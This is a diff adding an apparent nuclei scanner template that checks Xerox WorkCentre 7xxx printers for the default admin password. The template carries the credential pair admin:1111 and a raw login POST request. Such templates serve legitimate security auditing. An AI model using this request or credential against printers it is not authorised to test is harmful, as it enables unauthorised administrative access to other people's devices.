@@ -1,0 +1,50 @@
+id: xerox7-default-login
+name: Xerox WorkCentre 7xxx Printer Default Login
+author: MiroslavSotak
+severity: high
+description: Xerox WorkCentre 7xxx printer. default admin credentials admin:1111 were discovered.
+tags:
+- xerox
+- default-login
+- intrusive
+- vuln
+- nuclei
+references:
+- https://www.support.xerox.com/en-us/article/en/x_wc7556_en-O23530
+info:
+  cwe-id: CWE-522
+  cvss-score: 8.3
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:L
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /userpost/xerox.set HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    _fun_function=HTTP_Authenticate_fn&NextPage=%2Fproperties%2Fauthentication%2FluidLogin.php&webUsername={{username}}&webPassword={{password}}&frmaltDomain=default'
+  attack: pitchfork
+  payloads:
+    username:
+    - admin
+    password:
+    - '1111'
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: word
+    condition: and
+    words:
+    - window.opener.top.location.pathname
+    - Xerox Corporation
+  - type: word
+    negative: true
+    words:
+    - invalid
+    - errmsg
